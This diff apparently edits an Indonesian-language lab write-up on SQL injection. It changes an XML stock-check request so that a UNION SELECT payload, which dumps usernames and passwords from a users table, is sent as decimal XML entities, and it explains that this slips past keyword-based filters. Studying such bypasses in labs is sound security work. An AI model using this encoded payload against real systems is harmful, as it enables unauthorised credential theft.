@@ -268,17 +268,19 @@ UNION SELECT username || '~' || password FROM users
 
 ---
 
-### Example XML Request
+### Example XML Request (After Encoding)
+
+Payload asli `UNION SELECT username || '~' || password FROM users` diblokir filter, jadi yang benar-benar dikirim adalah versi ter-encode (dec_entities/hex_entities), misalnya:
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
 <stockCheck>
     <productId>1</productId>
-    <storeId>
-        UNION SELECT username || '~' || password FROM users
-    </storeId>
+    <storeId>1 &#85;&#78;&#73;&#79;&#78;&#32;&#83;&#69;&#76;&#69;&#67;&#84;&#32;&#117;&#115;&#101;&#114;&#110;&#97;&#109;&#101;&#32;&#124;&#124;&#32;&#39;&#126;&#39;&#32;&#124;&#124;&#32;&#112;&#97;&#115;&#115;&#119;&#111;&#114;&#100;&#32;&#70;&#82;&#79;&#77;&#32;&#117;&#115;&#101;&#114;&#115;</storeId>
 </stockCheck>
 ```
+
+XML parser akan men-decode entity ini menjadi `UNION SELECT username || '~' || password FROM users` sebelum diteruskan ke query backend, sehingga filter berbasis keyword mentah tidak sempat mendeteksinya.
 
 **Expected Result:**
 
